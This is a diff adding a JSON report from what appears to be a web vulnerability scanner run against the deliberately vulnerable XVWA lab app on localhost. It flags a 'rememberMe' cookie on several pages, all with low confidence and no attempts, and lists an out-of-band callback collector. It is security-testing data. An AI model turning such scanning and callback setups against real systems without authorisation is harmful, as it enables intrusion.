+        "s3DG6lY4oSMwJp6y1aj/t37WUY4+439XrbF04njIbMqjKKO0CdqI+pyVZxjtChRsYnjhHXz/OoZ0yfER0eWZhrs8urhx2SclkmYQjhbtN1yd7k4ostcC53K5pq/EfBJNZ2GaU9VTat5+yv0ahTEBC8uBQG8uF11t6xswvt2M3a+ojwaV76M3KsZbmAXNgnSEoFhsJSODFdIZp5uH2LndH/h/QuiwNL3SPdfFvSwEDBNCtHt8/lIdnLl8gL7giMvpO6AgYrpYi1ajzZ7+Pyjtzo3uFIzMD9boW5JsKEeWlpcCT7HSWtaCQceMjWV/WywE0eFd6sH0hRU9dtzJoI5m+VuCuHEY1hkzgfLtD79l/+ad+6yRizKTDxazPy5nc4iAYCeCcfDerUX5RCoB3CrlyWqLx45tJu1hvATFqDRq6fgjFifWFdZfaywrRYhMM4KzJNeUtwvOvSB66r1Fr3HnWR0+Q2orjC48F6JgB4oaOjZsxdB2zXFEoJc9tJR+/Vzn2JczlcRJ5r1oT9isfgLMwA=="
+      ],
+      "notes": "",
+      "occurrences": 1,
+      "oob_attempts": [],
+      "oob_token": "7abf83f21a1d",
+      "severity": "Low",
+      "severity_note": null,
+      "subtype": null,
+      "suggested_probe": "unknown",
+      "type": "Unknown",
+      "url": "http://127.0.0.1:9101/xvwa/vulnerabilities/php_object_injection/?r=a:2:{i:0;s:4:%22XVWA%22;i:1;s:33:%22Xtreme%20Vulnerable%20Web%20Application%22;}"
+    },
+    {
+      "attempts": [],
+      "confidence": "Low",
+      "evidence": "static-only",
+      "exploit_type": null,
+      "indicators": [],
+      "location": "cookie",
+      "method": "GET",
+      "mutations_count": 0,
+      "name": "rememberMe",
+      "normalized": [
+        "s3DG6lY4oSMwJp6y1aj/t37WUY4+439XrbF04njIbMqjKKO0CdqI+pyVZxjtChRsYnjhHXz/OoZ0yfER0eWZhrs8urhx2SclkmYQjhbtN1yd7k4ostcC53K5pq/EfBJNZ2GaU9VTat5+yv0ahTEBC8uBQG8uF11t6xswvt2M3a+ojwaV76M3KsZbmAXNgnSEoFhsJSODFdIZp5uH2LndH/h/QuiwNL3SPdfFvSwEDBNCtHt8/lIdnLl8gL7giMvpO6AgYrpYi1ajzZ7+Pyjtzo3uFIzMD9boW5JsKEeWlpcCT7HSWtaCQceMjWV/WywE0eFd6sH0hRU9dtzJoI5m+VuCuHEY1hkzgfLtD79l/+ad+6yRizKTDxazPy5nc4iAYCeCcfDerUX5RCoB3CrlyWqLx45tJu1hvATFqDRq6fgjFifWFdZfaywrRYhMM4KzJNeUtwvOvSB66r1Fr3HnWR0+Q2orjC48F6JgB4oaOjZsxdB2zXFEoJc9tJR+/Vzn2JczlcRJ5r1oT9isfgLMwA=="
+      ],
+      "notes": "",
+      "occurrences": 1,
+      "oob_attempts": [],
+      "oob_token": "998816cedc9e",
+      "severity": "Low",
+      "severity_note": null,
+      "subtype": null,
+      "suggested_probe": "unknown",
+      "type": "Unknown",
+      "url": "http://127.0.0.1:9101/xvwa/vulnerabilities/fileupload/"
+    },
+    {
+      "attempts": [],
+      "confidence": "Low",
+      "evidence": "static-only",
+      "exploit_type": null,
+      "indicators": [],
+      "location": "cookie",
+      "method": "GET",
+      "mutations_count": 0,
+      "name": "rememberMe",
+      "normalized": [
+        "s3DG6lY4oSMwJp6y1aj/t37WUY4+439XrbF04njIbMqjKKO0CdqI+pyVZxjtChRsYnjhHXz/OoZ0yfER0eWZhrs8urhx2SclkmYQjhbtN1yd7k4ostcC53K5pq/EfBJNZ2GaU9VTat5+yv0ahTEBC8uBQG8uF11t6xswvt2M3a+ojwaV76M3KsZbmAXNgnSEoFhsJSODFdIZp5uH2LndH/h/QuiwNL3SPdfFvSwEDBNCtHt8/lIdnLl8gL7giMvpO6AgYrpYi1ajzZ7+Pyjtzo3uFIzMD9boW5JsKEeWlpcCT7HSWtaCQceMjWV/WywE0eFd6sH0hRU9dtzJoI5m+VuCuHEY1hkzgfLtD79l/+ad+6yRizKTDxazPy5nc4iAYCeCcfDerUX5RCoB3CrlyWqLx45tJu1hvATFqDRq6fgjFifWFdZfaywrRYhMM4KzJNeUtwvOvSB66r1Fr3HnWR0+Q2orjC48F6JgB4oaOjZsxdB2zXFEoJc9tJR+/Vzn2JczlcRJ5r1oT9isfgLMwA=="
+      ],
+      "notes": "",
+      "occurrences": 1,
+      "oob_attempts": [],
+      "oob_token": "880300f97282",
+      "severity": "Low",
+      "severity_note": null,
+      "subtype": null,
+      "suggested_probe": "unknown",
+      "type": "Unknown",
+      "url": "http://127.0.0.1:9101/xvwa/vulnerabilities/sqli/"
+    },
+    {
+      "attempts": [],
+      "confidence": "Low",
+      "evidence": "static-only",
+      "exploit_type": null,
+      "indicators": [],
+      "location": "cookie",
+      "method": "GET",
+      "mutations_count": 0,
+      "name": "rememberMe",
+      "normalized": [
+        "s3DG6lY4oSMwJp6y1aj/t37WUY4+439XrbF04njIbMqjKKO0CdqI+pyVZxjtChRsYnjhHXz/OoZ0yfER0eWZhrs8urhx2SclkmYQjhbtN1yd7k4ostcC53K5pq/EfBJNZ2GaU9VTat5+yv0ahTEBC8uBQG8uF11t6xswvt2M3a+ojwaV76M3KsZbmAXNgnSEoFhsJSODFdIZp5uH2LndH/h/QuiwNL3SPdfFvSwEDBNCtHt8/lIdnLl8gL7giMvpO6AgYrpYi1ajzZ7+Pyjtzo3uFIzMD9boW5JsKEeWlpcCT7HSWtaCQceMjWV/WywE0eFd6sH0hRU9dtzJoI5m+VuCuHEY1hkzgfLtD79l/+ad+6yRizKTDxazPy5nc4iAYCeCcfDerUX5RCoB3CrlyWqLx45tJu1hvATFqDRq6fgjFifWFdZfaywrRYhMM4KzJNeUtwvOvSB66r1Fr3HnWR0+Q2orjC48F6JgB4oaOjZsxdB2zXFEoJc9tJR+/Vzn2JczlcRJ5r1oT9isfgLMwA=="
+      ],
+      "notes": "",
+      "occurrences": 1,
+      "oob_attempts": [],
+      "oob_token": "94e153e3e36d",
+      "severity": "Low",
+      "severity_note": null,
+      "subtype": null,
+      "suggested_probe": "unknown",
+      "type": "Unknown",
+      "url": "http://127.0.0.1:9101/xvwa/vulnerabilities/fi/?file=readme.txt"
+    },
+    {
+      "attempts": [],
+      "confidence": "Low",
+      "evidence": "static-only",
+      "exploit_type": null,
+      "indicators": [],
+      "location": "cookie",
+      "method": "GET",
+      "mutations_count": 0,
+      "name": "rememberMe",
+      "normalized": [
+        "s3DG6lY4oSMwJp6y1aj/t37WUY4+439XrbF04njIbMqjKKO0CdqI+pyVZxjtChRsYnjhHXz/OoZ0yfER0eWZhrs8urhx2SclkmYQjhbtN1yd7k4ostcC53K5pq/EfBJNZ2GaU9VTat5+yv0ahTEBC8uBQG8uF11t6xswvt2M3a+ojwaV76M3KsZbmAXNgnSEoFhsJSODFdIZp5uH2LndH/h/QuiwNL3SPdfFvSwEDBNCtHt8/lIdnLl8gL7giMvpO6AgYrpYi1ajzZ7+Pyjtzo3uFIzMD9boW5JsKEeWlpcCT7HSWtaCQceMjWV/WywE0eFd6sH0hRU9dtzJoI5m+VuCuHEY1hkzgfLtD79l/+ad+6yRizKTDxazPy5nc4iAYCeCcfDerUX5RCoB3CrlyWqLx45tJu1hvATFqDRq6fgjFifWFdZfaywrRYhMM4KzJNeUtwvOvSB66r1Fr3HnWR0+Q2orjC48F6JgB4oaOjZsxdB2zXFEoJc9tJR+/Vzn2JczlcRJ5r1oT9isfgLMwA=="
+      ],
+      "notes": "",
+      "occurrences": 1,
+      "oob_attempts": [],
+      "oob_token": "85c1485971f8",
+      "severity": "Low",
+      "severity_note": null,
+      "subtype": null,
+      "suggested_probe": "unknown",
+      "type": "Unknown",
+      "url": "http://127.0.0.1:9101/xvwa/vulnerabilities/fi/"
+    },
+    {
+      "attempts": [],
+      "confidence": "Low",
+      "evidence": "static-only",
+      "exploit_type": null,
+      "indicators": [],
+      "location": "cookie",
+      "method": "GET",
+      "mutations_count": 0,
+      "name": "rememberMe",
+      "normalized": [
+        "s3DG6lY4oSMwJp6y1aj/t37WUY4+439XrbF04njIbMqjKKO0CdqI+pyVZxjtChRsYnjhHXz/OoZ0yfER0eWZhrs8urhx2SclkmYQjhbtN1yd7k4ostcC53K5pq/EfBJNZ2GaU9VTat5+yv0ahTEBC8uBQG8uF11t6xswvt2M3a+ojwaV76M3KsZbmAXNgnSEoFhsJSODFdIZp5uH2LndH/h/QuiwNL3SPdfFvSwEDBNCtHt8/lIdnLl8gL7giMvpO6AgYrpYi1ajzZ7+Pyjtzo3uFIzMD9boW5JsKEeWlpcCT7HSWtaCQceMjWV/WywE0eFd6sH0hRU9dtzJoI5m+VuCuHEY1hkzgfLtD79l/+ad+6yRizKTDxazPy5nc4iAYCeCcfDerUX5RCoB3CrlyWqLx45tJu1hvATFqDRq6fgjFifWFdZfaywrRYhMM4KzJNeUtwvOvSB66r1Fr3HnWR0+Q2orjC48F6JgB4oaOjZsxdB2zXFEoJc9tJR+/Vzn2JczlcRJ5r1oT9isfgLMwA=="
+      ],
+      "notes": "",
+      "occurrences": 1,
+      "oob_attempts": [],
+      "oob_token": "a11c548266fa",
+      "severity": "Low",
+      "severity_note": null,
+      "subtype": null,
+      "suggested_probe": "unknown",
+      "type": "Unknown",
+      "url": "http://127.0.0.1:9101/xvwa/vulnerabilities/php_object_injection/"
+    },
+    {
+      "attempts": [],
+      "confidence": "Low",
+      "evidence": "static-only",
+      "exploit_type": null,
+      "indicators": [],
+      "location": "cookie",
+      "method": "POST",
+      "mutations_count": 0,
+      "name": "rememberMe",
+      "normalized": [
+        "s3DG6lY4oSMwJp6y1aj/t37WUY4+439XrbF04njIbMqjKKO0CdqI+pyVZxjtChRsYnjhHXz/OoZ0yfER0eWZhrs8urhx2SclkmYQjhbtN1yd7k4ostcC53K5pq/EfBJNZ2GaU9VTat5+yv0ahTEBC8uBQG8uF11t6xswvt2M3a+ojwaV76M3KsZbmAXNgnSEoFhsJSODFdIZp5uH2LndH/h/QuiwNL3SPdfFvSwEDBNCtHt8/lIdnLl8gL7giMvpO6AgYrpYi1ajzZ7+Pyjtzo3uFIzMD9boW5JsKEeWlpcCT7HSWtaCQceMjWV/WywE0eFd6sH0hRU9dtzJoI5m+VuCuHEY1hkzgfLtD79l/+ad+6yRizKTDxazPy5nc4iAYCeCcfDerUX5RCoB3CrlyWqLx45tJu1hvATFqDRq6fgjFifWFdZfaywrRYhMM4KzJNeUtwvOvSB66r1Fr3HnWR0+Q2orjC48F6JgB4oaOjZsxdB2zXFEoJc9tJR+/Vzn2JczlcRJ5r1oT9isfgLMwA=="
+      ],
+      "notes": "",
+      "occurrences": 1,
+      "oob_attempts": [],
+      "oob_token": "ce1b8673e07e",
+      "severity": "Low",
+      "severity_note": null,
+      "subtype": null,
+      "suggested_probe": "unknown",
+      "type": "Unknown",
+      "url": "http://127.0.0.1:9101/xvwa/vulnerabilities/sqli/"
+    }
+  ],
+  "stats": {
+    "after_filter": 9,
+    "duration_seconds": 33.7,
+    "dynamic_strong": 0,
+    "findings": 9,
+    "finished_at": "2026-12-10T21:06:09+07:00",
+    "oob": {
+      "base_domain": "oob.ethicquocthesis.id.vn",
+      "collector": "http://157.245.194.153",
+      "confirmed": 0,
+      "status": "ran",
+      "tokens_polled": 2
+    },
+    "started_at": "2026-12-10T21:05:35+07:00",
+    "vectors_scanned": 154
+  },
+  "target": "127.0.0.1:9101"
+}
